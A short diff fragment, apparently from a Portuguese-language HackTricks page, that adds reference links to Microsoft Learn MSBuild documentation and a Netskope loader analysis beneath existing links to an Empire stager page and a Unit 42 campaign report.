 - [27] [multi_generate_agent | Wiki do Empire](https://bc-security.gitbook.io/empire-wiki/stagers/multi_generate_agent)
 - [28] [Unit 42 - Campanha Blinder Tunnel tem como alvo a infraestrutura iraquiana](https://unit42.paloaltonetworks.com/blinder-tunnel-targets-critical-infrastructure/)
+- [29] [Microsoft Learn - Elemento UsingTask (MSBuild)](https://learn.microsoft.com/en-us/visualstudio/msbuild/usingtask-element-msbuild?view=visualstudio)
+- [30] [Microsoft Learn - Escrever tarefas para MSBuild](https://learn.microsoft.com/en-us/visualstudio/msbuild/task-writing?view=visualstudio)
+- [31] [Netskope Threat Labs - Por dentro da nova cadeia do PavinLoader](https://threatlabs.netskope.com/blog/2026/11/inside-pavinloader)
 
 {{#include ../../banners/hacktricks-training.md}}
